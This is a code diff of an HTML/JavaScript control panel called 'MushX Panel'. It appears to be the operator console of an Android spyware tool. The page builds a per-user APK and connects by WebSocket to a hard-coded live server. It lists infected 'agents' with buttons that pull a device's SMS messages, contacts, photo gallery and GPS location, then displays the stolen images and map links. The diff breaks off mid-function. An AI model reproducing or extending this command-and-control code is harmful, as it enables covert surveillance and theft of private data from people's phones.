@@ -1,539 +1,342 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<title>MushXPanel</title>
-<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=DM+Sans:wght@300;400;500;600&display=swap" rel="stylesheet">
-<style>
-*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
-:root{
-  --bg:#060910;
-  --s1:#0a0f1a;
-  --s2:#0e1522;
-  --s3:#121b2e;
-  --b1:#1c2740;
-  --b2:#243352;
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MushX Panel</title>
+    <style>
+        :root {
+            --bg-dark: #121212;
+            --bg-panel: #1e1e1e;
+            --accent: #bb86fc;
+            --text-main: #e0e0e0;
+            --text-dim: #a0a0a0;
+            --success: #03dac6;
+            --danger: #cf6679;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: var(--bg-dark);
+            color: var(--text-main);
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        header {
+            background-color: var(--bg-panel);
+            padding: 12px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #333;
+        }
+        header h1 { font-size: 1.2rem; color: var(--accent); }
+        .container {
+            display: flex;
+            flex: 1;
+            overflow: hidden;
+        }
+        /* Sidebar: Connected Devices */
+        .sidebar {
+            width: 300px;
+            background-color: var(--bg-panel);
+            border-right: 1px solid #333;
+            display: flex;
+            flex-direction: column;
+            /* FIX: Prevent sidebar from being too short on mobile */
+            min-height: 300px; 
+            max-height: 100%;
+            overflow-y: auto;
+        }
+        .sidebar-header {
+            padding: 15px;
+            font-weight: bold;
+            border-bottom: 1px solid #333;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .device-list {
+            padding: 10px;
+            overflow-y: auto;
+            flex: 1;
+        }
+        .device-card {
+            background-color: #2c2c2c;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 10px;
+            border-left: 3px solid var(--accent);
+        }
+        .device-id { font-weight: bold; font-size: 0.9rem; margin-bottom: 8px; word-break: break-all; }
+        .device-status { font-size: 0.8rem; color: var(--success); margin-bottom: 10px; }
+        
+        /* FIX: 2-column grid for buttons so they fit on mobile */
+        .btn-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px;
+        }
+        .btn {
+            background-color: #3a3a3a;
+            color: var(--text-main);
+            border: 1px solid #555;
+            border-radius: 4px;
+            padding: 8px;
+            cursor: pointer;
+            font-size: 0.85rem;
+            transition: background 0.2s;
+        }
+        .btn:hover { background-color: #4a4a4a; }
+        .btn-location { border-color: var(--success); color: var(--success); }
+        .btn-location:hover { background-color: rgba(3, 218, 198, 0.1); }
 
-  --txt:#7a92b8;
-  --txt2:#b0c4de;
-  --white:#ddeaf8;
+        /* Main Terminal Area */
+        .main-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            padding: 20px;
+            overflow: hidden;
+        }
+        .terminal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+        .terminal {
+            flex: 1;
+            background-color: #000;
+            border: 1px solid #333;
+            border-radius: 6px;
+            padding: 15px;
+            overflow-y: auto;
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 0.9rem;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+        }
+        .log-entry { margin-bottom: 8px; border-bottom: 1px solid #222; padding-bottom: 8px; }
+        .log-time { color: var(--text-dim); font-size: 0.8rem; margin-right: 8px; }
+        .log-data { color: var(--text-main); }
+        .log-data a { color: var(--success); text-decoration: underline; }
 
-  --cyan:#22d3ee;
-  --cyan-dim:rgba(34,211,238,0.07);
-  --cyan-mid:rgba(34,211,238,0.15);
-  --cyan-glow:rgba(34,211,238,0.25);
+        /* Gallery Viewer */
+        .gallery-viewer {
+            display: none;
+            margin-top: 15px;
+            text-align: center;
+            background: #000;
+            padding: 10px;
+            border-radius: 6px;
+            border: 1px solid #333;
+        }
+        .gallery-viewer img { max-width: 100%; max-height: 400px; border-radius: 4px; }
+        .gallery-controls {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-top: 10px;
+            align-items: center;
+        }
 
-  --emerald:#10b981;
-  --emerald-dim:rgba(16,185,129,0.08);
-  --rose:#f43f5e;
-  --rose-dim:rgba(244,63,94,0.1);
-  --amber:#f59e0b;
-
-  --mono:'IBM Plex Mono',monospace;
-  --sans:'DM Sans',sans-serif;
-  --r:6px;
-}
-
-html,body{height:100%;background:var(--bg);color:var(--txt2);font-family:var(--sans);font-size:14px;line-height:1.5;overflow:hidden}
-
-::-webkit-scrollbar{width:3px}
-::-webkit-scrollbar-track{background:transparent}
-::-webkit-scrollbar-thumb{background:var(--b2);border-radius:3px}
-::-webkit-scrollbar-thumb:hover{background:var(--cyan)}
-
-/* ─── AUTH ─── */
-#auth-page{
-  display:flex;align-items:center;justify-content:center;
-  height:100vh;padding:20px;
-  background:var(--bg);
-  background-image:
-    radial-gradient(ellipse 60% 40% at 50% -10%, rgba(34,211,238,0.06) 0%, transparent 70%),
-    radial-gradient(ellipse 40% 30% at 80% 110%, rgba(16,185,129,0.04) 0%, transparent 60%);
-}
-
-.auth-wrap{width:100%;max-width:360px}
-
-.auth-mark{display:flex;align-items:center;gap:14px;margin-bottom:36px}
-.auth-shield{
-  width:42px;height:42px;flex-shrink:0;
-  background:var(--cyan-dim);border:1px solid rgba(34,211,238,0.18);
-  border-radius:10px;display:flex;align-items:center;justify-content:center;
-}
-.auth-name{font-size:18px;font-weight:600;color:var(--white);letter-spacing:-0.3px}
-.auth-name em{color:var(--cyan);font-style:normal}
-.auth-tagline{font-size:12px;color:var(--txt);margin-top:1px;font-family:var(--mono)}
-
-.auth-box{
-  background:var(--s1);
-  border:1px solid var(--b1);
-  border-radius:10px;
-  padding:28px;
-  box-shadow:0 0 0 1px rgba(34,211,238,0.03), 0 24px 56px rgba(0,0,0,0.6);
-}
-
-.seg{display:flex;background:var(--bg);border:1px solid var(--b1);border-radius:var(--r);padding:3px;gap:3px;margin-bottom:24px}
-.seg-btn{flex:1;padding:7px;text-align:center;font-size:12px;font-weight:500;cursor:pointer;color:var(--txt);border-radius:4px;transition:all 0.18s;border:none;background:transparent;font-family:var(--sans)}
-.seg-btn.on{background:var(--s3);color:var(--white);box-shadow:0 1px 4px rgba(0,0,0,0.4)}
-
-.fld{margin-bottom:14px}
-.fld-label{font-family:var(--mono);font-size:10px;font-weight:500;color:var(--txt);letter-spacing:0.6px;margin-bottom:5px}
-.fld-wrap{position:relative}
-.fld-icon{position:absolute;left:11px;top:50%;transform:translateY(-50%);pointer-events:none;color:var(--b2)}
-input[type=text],input[type=password]{
-  width:100%;padding:10px 12px 10px 36px;
-  background:var(--s2);border:1px solid var(--b1);
-  border-radius:var(--r);color:var(--white);
-  font-family:var(--sans);font-size:13px;
-  outline:none;transition:border-color 0.15s, box-shadow 0.15s;
-}
-input:focus{border-color:rgba(34,211,238,0.5);box-shadow:0 0 0 3px var(--cyan-dim)}
-input::placeholder{color:var(--b2)}
-
-.btn-cta{
-  width:100%;padding:11px;
-  background:var(--cyan);color:#050810;
-  border:none;border-radius:var(--r);
-  font-family:var(--sans);font-size:13px;font-weight:600;
-  cursor:pointer;margin-top:4px;letter-spacing:0.2px;
-  transition:background 0.15s, box-shadow 0.15s;
-}
-.btn-cta:hover{background:#38e8ff;box-shadow:0 0 24px var(--cyan-glow)}
-
-.auth-notice{font-size:11px;margin-top:12px;text-align:center;display:none;padding:8px 10px;border-radius:var(--r);font-family:var(--mono)}
-.auth-notice.err{color:var(--rose);background:var(--rose-dim);border:1px solid rgba(244,63,94,0.2)}
-.auth-notice.ok{color:var(--emerald);background:var(--emerald-dim);border:1px solid rgba(16,185,129,0.2)}
-
-/* ─── DASHBOARD ─── */
-#dashboard{display:none;height:100vh;flex-direction:column;overflow:hidden}
-
-/* TOPBAR */
-.bar{
-  height:48px;background:var(--s1);border-bottom:1px solid var(--b1);
-  display:flex;align-items:center;padding:0 12px;gap:8px;flex-shrink:0;
-  min-width:0;overflow:hidden;
-}
-.bar-brand{display:flex;align-items:center;gap:8px;font-size:14px;font-weight:600;color:var(--white);letter-spacing:-0.2px;white-space:nowrap;flex-shrink:0}
-.bar-brand em{color:var(--cyan);font-style:normal}
-.bar-shield{
-  width:28px;height:28px;background:var(--cyan-dim);
-  border:1px solid rgba(34,211,238,0.15);border-radius:7px;
-  display:flex;align-items:center;justify-content:center;flex-shrink:0;
-}
-.spacer{flex:1;min-width:4px}
-.chip{
-  font-family:var(--mono);font-size:10px;color:var(--txt);
-  background:var(--s2);border:1px solid var(--b1);
-  border-radius:20px;padding:4px 10px;white-space:nowrap;flex-shrink:1;min-width:0;overflow:hidden;text-overflow:ellipsis;max-width:160px;
-}
-.chip strong{color:var(--cyan);font-weight:500}
-.chip-label{display:inline}
-.live-chip{display:flex;align-items:center;gap:6px;font-family:var(--mono);font-size:10px;color:var(--txt);background:var(--s2);border:1px solid var(--b1);border-radius:20px;padding:4px 10px;white-space:nowrap;flex-shrink:0}
-.pulse{width:5px;height:5px;border-radius:50%;background:var(--emerald);box-shadow:0 0 5px var(--emerald);animation:pk 2.2s ease infinite;flex-shrink:0}
-@keyframes pk{0%,100%{opacity:1;transform:scale(1)}50%{opacity:0.4;transform:scale(0.8)}}
-.btn-logout{
-  display:flex;align-items:center;gap:5px;flex-shrink:0;
-  background:transparent;border:1px solid var(--b1);
-  color:var(--txt);border-radius:var(--r);padding:5px 10px;
-  font-size:12px;font-family:var(--sans);cursor:pointer;
-  transition:color 0.15s, border-color 0.15s, background 0.15s;white-space:nowrap;
-}
-.btn-logout:hover{color:var(--rose);border-color:rgba(244,63,94,0.4);background:var(--rose-dim)}
-.logout-text{display:inline}
-@media(max-width:480px){
-  .bar{padding:0 10px;gap:6px}
-  .bar-brand{font-size:13px;gap:6px}
-  .chip-label{display:none}
-  .chip{padding:4px 9px}
-  .logout-text{display:none}
-  .btn-logout{padding:5px 8px}
-}
-
-/* LAYOUT */
-.layout{display:grid;grid-template-columns:264px 1fr;flex:1;overflow:hidden;min-height:0}
-@media(max-width:640px){.layout{grid-template-columns:1fr;grid-template-rows:auto 1fr}.side{max-height:220px;border-right:none;border-bottom:1px solid var(--b1)}}
-
-/* SIDEBAR */
-.side{background:var(--s1);border-right:1px solid var(--b1);overflow-y:auto;padding:14px;display:flex;flex-direction:column;gap:14px;min-height:0}
-
-.sec-head{font-family:var(--mono);font-size:9px;font-weight:600;color:var(--txt);letter-spacing:1.4px;margin-bottom:8px;text-transform:uppercase}
-
-/* APK card */
-.apk-card{background:var(--s2);border:1px solid var(--b1);border-radius:8px;padding:14px}
-.apk-id{
-  font-family:var(--mono);font-size:11px;color:var(--cyan);
-  background:var(--cyan-dim);border:1px solid rgba(34,211,238,0.14);
-  border-radius:4px;padding:5px 10px;margin-bottom:12px;
-  overflow:hidden;text-overflow:ellipsis;white-space:nowrap;
-}
-.btn-build{
-  width:100%;padding:9px 12px;
-  background:transparent;color:var(--cyan);
-  border:1px solid rgba(34,211,238,0.3);border-radius:var(--r);
-  font-family:var(--sans);font-size:12px;font-weight:500;cursor:pointer;
-  display:flex;align-items:center;justify-content:center;gap:7px;
-  transition:all 0.18s;
-}
-.btn-build:hover:not(:disabled){background:var(--cyan);color:#050810;border-color:var(--cyan);box-shadow:0 0 18px var(--cyan-glow)}
-.btn-build:disabled{opacity:0.35;cursor:not-allowed}
-.build-st{font-family:var(--mono);font-size:10px;color:var(--txt);margin-top:9px;text-align:center;min-height:14px}
-
-/* Device cards */
-.dev-list{flex:1;overflow-y:auto;min-height:0}
-.dev-card{
-  background:var(--s2);border:1px solid var(--b1);
-  border-radius:8px;padding:12px;margin-bottom:8px;
-  transition:border-color 0.18s;
-}
-.dev-card:hover{border-color:var(--b2)}
-.dev-head{display:flex;align-items:center;gap:8px;margin-bottom:11px}
-.dot-on{width:6px;height:6px;border-radius:50%;background:var(--emerald);box-shadow:0 0 6px var(--emerald);flex-shrink:0}
-.dot-off{width:6px;height:6px;border-radius:50%;background:var(--rose);flex-shrink:0}
-.dev-id{font-family:var(--mono);font-size:11px;color:var(--white);flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
-.badge-on{font-size:9px;padding:2px 7px;border-radius:10px;font-weight:600;letter-spacing:0.4px;background:var(--emerald-dim);color:var(--emerald);border:1px solid rgba(16,185,129,0.2)}
-.badge-off{font-size:9px;padding:2px 7px;border-radius:10px;font-weight:600;letter-spacing:0.4px;background:var(--rose-dim);color:var(--rose);border:1px solid rgba(244,63,94,0.2)}
-.cmd-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:5px}
-.cmd{
-  background:var(--s3);border:1px solid var(--b1);border-radius:5px;
-  padding:7px 4px;font-size:10px;font-family:var(--sans);font-weight:500;
-  cursor:pointer;text-align:center;color:var(--txt2);
-  display:flex;flex-direction:column;align-items:center;gap:3px;
-  transition:all 0.14s;
-}
-.cmd:hover{background:var(--cyan-dim);border-color:rgba(34,211,238,0.3);color:var(--cyan)}
-.cmd svg{width:14px;height:14px}
-.no-dev{text-align:center;color:var(--txt);font-size:11px;padding:28px 0;font-family:var(--mono);line-height:2}
-
-/* ─── OUTPUT PANEL ─── */
-.out-panel{display:flex;flex-direction:column;padding:14px;gap:10px;min-height:0;overflow:hidden}
-.out-bar{display:flex;align-items:center;justify-content:space-between;flex-shrink:0}
-.out-label{font-family:var(--mono);font-size:10px;font-weight:500;color:var(--txt);letter-spacing:0.8px;display:flex;align-items:center;gap:7px}
-.btn-clear{
-  background:transparent;border:1px solid var(--b1);color:var(--txt);
-  border-radius:var(--r);padding:4px 11px;font-size:11px;font-family:var(--sans);cursor:pointer;
-  transition:all 0.14s;
-}
-.btn-clear:hover{color:var(--rose);border-color:rgba(244,63,94,0.3);background:var(--rose-dim)}
-
-/* TERMINAL */
-.term{
-  flex:1;background:#04080f;border:1px solid var(--b1);
-  border-radius:8px;padding:14px 16px;
-  font-family:var(--mono);font-size:12px;color:#34d399;
-  white-space:pre-wrap;overflow-y:auto;line-height:1.8;min-height:0;
-}
-.term .idle{color:var(--txt)}
-
-/* GALLERY */
-.gallery{display:none;flex-direction:column;gap:9px;overflow:hidden;min-height:0;flex:1}
-.gal-frame{
-  flex:1;background:#04080f;border:1px solid var(--b1);border-radius:8px;
-  overflow:hidden;display:flex;align-items:center;justify-content:center;position:relative;min-height:0;
-}
-.gal-frame img{max-width:100%;max-height:100%;object-fit:contain;display:block}
-.gal-loading{color:var(--txt);font-family:var(--mono);font-size:11px;position:absolute;text-align:center}
-.gal-controls{display:flex;align-items:center;justify-content:space-between;gap:8px;flex-shrink:0}
-.gal-nav{display:flex;align-items:center;gap:8px}
-.btn-nav{
-  background:var(--cyan-dim);border:1px solid rgba(34,211,238,0.2);
-  color:var(--cyan);border-radius:var(--r);padding:7px 16px;
-  font-size:11px;cursor:pointer;transition:all 0.14s;font-family:var(--sans);font-weight:500;
-}
-.btn-nav:hover:not(:disabled){background:var(--cyan);color:#050810;box-shadow:0 0 14px var(--cyan-glow)}
-.btn-nav:disabled{opacity:0.2;cursor:not-allowed;border-color:var(--b1);background:transparent;color:var(--txt)}
-.gal-counter{font-family:var(--mono);font-size:10px;color:var(--cyan);background:var(--cyan-dim);border:1px solid rgba(34,211,238,0.14);border-radius:20px;padding:4px 12px}
-.btn-save{
-  background:var(--s2);border:1px solid var(--b1);color:var(--txt2);
-  border-radius:var(--r);padding:7px 12px;font-size:11px;font-family:var(--sans);
-  text-decoration:none;transition:all 0.14s;font-weight:500;
-}
-.btn-save:hover{color:var(--emerald);border-color:rgba(16,185,129,0.3);background:var(--emerald-dim)}
-</style>
+        /* Mobile Responsiveness */
+        @media (max-width: 768px) {
+            .container { flex-direction: column; }
+            .sidebar { 
+                width: 100%; 
+                max-height: 40vh; /* FIX: Allow scrolling on mobile instead of cutting off */
+                border-right: none;
+                border-bottom: 1px solid #333;
+            }
+            .main-content { padding: 10px; }
+        }
+    </style>
 </head>
 <body>
-
-<!-- AUTH -->
-<div id="auth-page">
-  <div class="auth-wrap">
-    <div class="auth-mark">
-      <div class="auth-shield">
-        <svg width="22" height="22" viewBox="0 0 36 36" fill="none">
-          <path d="M18 4L31 10V20C31 27.7 25.3 34.5 18 36.5C10.7 34.5 5 27.7 5 20V10L18 4Z" stroke="#22d3ee" stroke-width="1.6" fill="none" stroke-linejoin="round"/>
-          <path d="M12 18L16 22L24 14" stroke="#22d3ee" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
-        </svg>
-      </div>
-      <div>
-        <div class="auth-name">MushX<em>Panel</em></div>
-      </div>
-    </div>
-    <div class="auth-box">
-      <div class="seg">
-        <button class="seg-btn on" id="tab-login" onclick="switchTab('login')">Sign In</button>
-        <button class="seg-btn" id="tab-register" onclick="switchTab('register')">Register</button>
-      </div>
-      <div class="fld">
-        <div class="fld-label">username</div>
-        <div class="fld-wrap">
-          <span class="fld-icon"><svg width="15" height="15" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="6" r="2.8" stroke="currentColor" stroke-width="1.4"/><path d="M2.5 14c0-3 2.5-5 5.5-5s5.5 2 5.5 5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/></svg></span>
-          <input type="text" id="auth-user" placeholder="your username" autocomplete="off">
+    <header>
+        <h1>MushX Panel</h1>
+        <div>
+            <span id="build-id" style="color: var(--text-dim); margin-right: 15px;">build: unknown</span>
+            <button class="btn" onclick="logout()">Logout</button>
         </div>
-      </div>
-      <div class="fld">
-        <div class="fld-label">password</div>
-        <div class="fld-wrap">
-          <span class="fld-icon"><svg width="15" height="15" viewBox="0 0 16 16" fill="none"><rect x="3" y="7" width="10" height="8" rx="1.5" stroke="currentColor" stroke-width="1.4"/><path d="M5 7V5a3 3 0 016 0v2" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/></svg></span>
-          <input type="password" id="auth-pass" placeholder="••••••••">
+    </header>
+
+    <div class="container">
+        <!-- Sidebar: Connected Devices -->
+        <div class="sidebar">
+            <div class="sidebar-header">
+                <span>Connected Devices</span>
+                <span id="device-count" style="color: var(--accent);">0</span>
+            </div>
+            <div class="device-list" id="device-list">
+                <div style="text-align: center; color: var(--text-dim); padding: 20px;">
+                    Waiting for agents…
+                </div>
+            </div>
         </div>
-      </div>
-      <button class="btn-cta" id="auth-btn" onclick="doAuth()">Sign In</button>
-      <div class="auth-notice" id="auth-msg"></div>
-    </div>
-  </div>
-</div>
 
-<!-- DASHBOARD -->
-<div id="dashboard">
-  <div class="bar">
-    <div class="bar-shield">
-      <svg width="18" height="18" viewBox="0 0 36 36" fill="none">
-        <path d="M18 4L31 10V20C31 27.7 25.3 34.5 18 36.5C10.7 34.5 5 27.7 5 20V10L18 4Z" stroke="#22d3ee" stroke-width="1.5" fill="none"/>
-        <path d="M12 18L16 22L24 14" stroke="#22d3ee" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
-      </svg>
-    </div>
-    <div class="bar-brand">MushX<em>Panel</em></div>
-    <div class="spacer"></div>
-    <div class="chip"><span class="chip-label">build </span><strong id="topbar-build-id">—</strong></div>
-    <div class="live-chip"><span class="pulse"></span><span id="node-count">0 nodes</span></div>
-    <button class="btn-logout" onclick="doLogout()">
-      <svg width="13" height="13" viewBox="0 0 14 14" fill="none"><path d="M5 2H2v10h3M9 10l3-3-3-3M12 7H5" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
-      <span class="logout-text">Logout</span>
-    </button>
-  </div>
+        <!-- Main Content: Terminal & Gallery -->
+        <div class="main-content">
+            <div class="terminal-header">
+                <h3>TERMINAL</h3>
+                <button class="btn" onclick="clearTerminal()">Clear</button>
+            </div>
+            <div class="terminal" id="terminal">
+                <div class="log-entry"><span class="log-time">[System]</span> Waiting for data…</div>
+            </div>
 
-  <div class="layout">
-    <div class="side">
-      <div>
-        <div class="sec-head">Your APK</div>
-        <div class="apk-card">
-          <div class="apk-id" id="build-id-label">—</div>
-          <button class="btn-build" id="build-btn" onclick="buildApk()">
-            <svg width="13" height="13" viewBox="0 0 14 14" fill="none"><path d="M7 1v8M4 6l3 3 3-3M2 11h10" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
-            Build APK
-          </button>
-          <div class="build-st" id="build-status"></div>
+            <!-- Gallery Viewer (Hidden by default) -->
+            <div class="gallery-viewer" id="gallery-viewer">
+                <img id="gallery-img" src="" alt="Loading image…">
+                <div class="gallery-controls">
+                    <button class="btn" onclick="prevImage()">← Prev</button>
+                    <span id="gallery-index">0 / 0</span>
+                    <button class="btn" onclick="nextImage()">Next →</button>
+                    <button class="btn" onclick="closeGallery()">Close</button>
+                </div>
+            </div>
         </div>
-      </div>
-
-      <div style="flex:1;display:flex;flex-direction:column;min-height:0;overflow:hidden">
-        <div class="sec-head">Connected Devices</div>
-        <div class="dev-list" id="devices"><div class="no-dev">No devices connected<br>waiting for agents…</div></div>
-      </div>
     </div>
 
-    <div class="out-panel">
-      <div class="out-bar">
-        <div class="out-label" id="panel-title">
-          <svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg>
-          TERMINAL
-        </div>
-        <button class="btn-clear" onclick="clearOutput()">Clear</button>
-      </div>
+    <script>
+        // CONFIGURATION: Update this to match your server's admin WebSocket endpoint
+        const WS_URL = "wss://my-panel-61yx.onrender.com/ws/admin"; 
+        
+        let ws;
+        let devices = {};
+        let currentGalleryDevice = null;
+        let currentImageIndex = 0;
+        let totalImages = 0;
 
-      <div class="term" id="output-box"><span class="idle">Waiting for data…</span></div>
+        function connect() {
+            ws = new WebSocket(WS_URL);
+            
+            ws.onopen = () => {
+                log("System", "Connected to panel server.");
+            };
 
-      <div class="gallery" id="gallery-viewer">
-        <div class="gal-frame">
-          <span class="gal-loading" id="gallery-loading">Loading image…</span>
-          <img id="gallery-img" src="" alt="" style="display:none">
-        </div>
-        <div class="gal-controls">
-          <div class="gal-nav">
-            <button class="btn-nav" id="btn-prev" onclick="galleryNav(-1)" disabled>← Prev</button>
-            <span class="gal-counter" id="gallery-counter">— / —</span>
-            <button class="btn-nav" id="btn-next" onclick="galleryNav(1)">Next →</button>
-          </div>
-          <a class="btn-save" id="gallery-save" download="photo.jpg">Save</a>
-        </div>
-      </div>
-    </div>
-  </div>
-</div>
+            ws.onmessage = (event) => {
+                try {
+                    const data = JSON.parse(event.data);
+                    
+                    if (data.type === "device_list") {
+                        updateDeviceList(data.devices);
+                    } 
+                    else if (data.type === "output") {
+                        log(data.deviceId || "Unknown", data.data);
+                    } 
+                    else if (data.type === "location") {
+                        const lat = data.latitude;
+                        const lon = data.longitude;
+                        const acc = data.accuracy || "Unknown";
+                        const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                        const html = `📍 <b>Location Received</b><br>Latitude: ${lat}<br>Longitude: ${lon}<br>Accuracy: ${acc}m<br><br><a href="${mapsUrl}" target="_blank">Open in Google Maps</a>`;
+                        log(data.deviceId || "Unknown", html);
+                    } 
+                    else if (data.type === "gallery") {
+                        currentGalleryDevice = data.deviceId;
+                        currentImageIndex = data.index;
+                        totalImages = data.total;
+                        document.getElementById("gallery-index").innerText = `${currentImageIndex + 1} / ${totalImages}`;
+                        document.getElementById("gallery-img").src = `data:image/jpeg;base64,${data.image}`;
+                        document.getElementById("gallery-viewer").style.display = "block";
+                        log(data.deviceId, `Gallery image ${currentImageIndex + 1} loaded.`);
+                    }
+                } catch (e) {
+                    console.error("Parse error:", e);
+                }
+            };
 
-<script>
-let ws,currentDevice=null,galleryIndex=0,galleryWaiting=false;
-let authMode='login',userBuildId='',sessionToken='';
-let buildPolling=null;
+            ws.onclose = () => {
+                log("System", "Disconnected. Reconnecting in 5s...");
+                setTimeout(connect, 5000);
+            };
+        }
 
-function switchTab(mode){
-  authMode=mode;
-  document.getElementById('tab-login').className='seg-btn'+(mode==='login'?' on':'');
-  document.getElementById('tab-register').className='seg-btn'+(mode==='register'?' on':'');
-  document.getElementById('auth-btn').textContent=mode==='login'?'Sign In':'Create Account';
-  document.getElementById('auth-msg').style.display='none';
-}
+        function updateDeviceList(deviceArray) {
+            const listEl = document.getElementById("device-list");
+            const countEl = document.getElementById("device-count");
+            
+            if (!deviceArray || deviceArray.length === 0) {
+                listEl.innerHTML = '<div style="text-align: center; color: var(--text-dim); padding: 20px;">No devices connected</div>';
+                countEl.innerText = "0";
+                return;
+            }
 
-function showMsg(msg,type){
-  let el=document.getElementById('auth-msg');
-  el.textContent=msg;el.className='auth-notice '+type;el.style.display='block';
-}
+            countEl.innerText = deviceArray.length;
+            listEl.innerHTML = "";
 
-async function doAuth(){
-  let u=document.getElementById('auth-user').value.trim();
-  let p=document.getElementById('auth-pass').value;
-  if(!u||!p){showMsg('Please fill in all fields','err');return;}
-  let res=await fetch('/api/'+authMode,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})});
-  let data=await res.json();
-  if(!res.ok){showMsg(data.error||'An error occurred','err');return;}
-  if(authMode==='register'){showMsg('Account created — sign in to continue','ok');switchTab('login');return;}
-  sessionToken=data.token;userBuildId=data.build_id;
-  document.getElementById('auth-page').style.display='none';
-  document.getElementById('dashboard').style.display='flex';
-  document.getElementById('build-id-label').textContent=userBuildId;
-  document.getElementById('topbar-build-id').textContent=userBuildId;
-  connectWS();
-}
+            deviceArray.forEach(device => {
+                const card = document.createElement("div");
+                card.className = "device-card";
+                card.innerHTML = `
+                    <div class="device-id">ID: ${device.id}</div>
+                    <div class="device-status">● Online</div>
+                    <div class="btn-grid">
+                        <button class="btn" onclick="sendCmd('${device.id}', 'get_sms')">📱 SMS</button>
+                        <button class="btn" onclick="sendCmd('${device.id}', 'get_contacts')">👤 Contacts</button>
+                        <button class="btn" onclick="sendCmd('${device.id}', 'get_gallery', 0)">🖼️ Gallery</button>
+                        <button class="btn btn-location" onclick="sendCmd('${device.id}', 'get_location')">📍 Location</button>
+                    </div>
+                `;
+                listEl.appendChild(card);
+            });
+        }
 
-document.getElementById('auth-pass').addEventListener('keydown',e=>{if(e.key==='Enter')doAuth()});
+        function sendCmd(deviceId, action, index = 0) {
+            if (!ws || ws.readyState !== WebSocket.OPEN) {
+                log("System", "Error: Not connected to server.");
+                return;
+            }
+            const payload = { action: action, deviceId: deviceId };
+            if (action === "get_gallery") {
+                payload.index = index;
+            }
+            ws.send(JSON.stringify(payload));
+            log("System", `Sent command [${action}] to ${deviceId}`);
+        }
 
-function doLogout(){
-  sessionToken='';userBuildId='';
-  document.getElementById('dashboard').style.display='none';
-  document.getElementById('auth-page').style.display='flex';
-  if(ws)ws.close();
-}
+        function log(source, message) {
+            const terminal = document.getElementById("terminal");
+            const entry = document.createElement("div");
+            entry.className = "log-entry";
+            const time = new Date().toLocaleTimeString();
+            entry.innerHTML = `<span class="log-time">[${time}] ${source}:</span> <span class="log-data">${message}</span>`;
+            terminal.appendChild(entry);
+            terminal.scrollTop = terminal.scrollHeight;
+        }
 
-function connectWS(){
-  let proto=location.protocol==='https:'?'wss://':'ws://';
-  ws=new WebSocket(proto+location.host+'/ws/panel/'+userBuildId);
-  ws.onmessage=function(e){
-    let msg=JSON.parse(e.data);
-    if(msg.type==='device_list')renderDevices(msg.devices);
-    else if(msg.type==='output')showTerminal(msg.data);
-    else if(msg.type==='gallery'){showGalleryImage(msg.image,msg.index,msg.total);galleryWaiting=false;}
-  };
-  ws.onclose=()=>setTimeout(connectWS,3000);
-}
+        function clearTerminal() {
+            document.getElementById("terminal").innerHTML = '<div class="log-entry"><span class="log-time">[System]</span> Terminal cleared.</div>';
+        }
 
-function showTerminal(text){
-  document.getElementById('panel-title').innerHTML='<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> TERMINAL';
-  document.getElementById('output-box').style.display='block';
-  document.getElementById('gallery-viewer').style.display='none';
-  let box=document.getElementById('output-box');
-  box.innerHTML='';box.appendChild(document.createTextNode(text));
-}
+        function prevImage() {
+            if (currentImageIndex > 0 && currentGalleryDevice) {
+                sendCmd(currentGalleryDevice, "get_gallery", currentImageIndex - 1);
+            }
+        }
 
-function showGalleryImage(b64,index,total){
-  document.getElementById('output-box').style.display='none';
-  document.getElementById('gallery-viewer').style.display='flex';
-  galleryIndex=index;
-  let src='data:image/jpeg;base64,'+b64;
-  document.getElementById('gallery-loading').style.display='none';
-  let img=document.getElementById('gallery-img');
-  img.src=src;img.style.display='block';
-  document.getElementById('gallery-save').href=src;
-  document.getElementById('gallery-save').download='photo_'+(index+1)+'.jpg';
-  document.getElementById('gallery-counter').textContent=(index+1)+' / '+total;
-  document.getElementById('btn-prev').disabled=(index===0);
-  document.getElementById('btn-next').disabled=(index>=total-1);
-}
+        function nextImage() {
+            if (currentImageIndex < totalImages - 1 && currentGalleryDevice) {
+                sendCmd(currentGalleryDevice, "get_gallery", currentImageIndex + 1);
+            }
+        }
 
-function galleryNav(dir){
-  if(galleryWaiting||!currentDevice)return;
-  galleryWaiting=true;
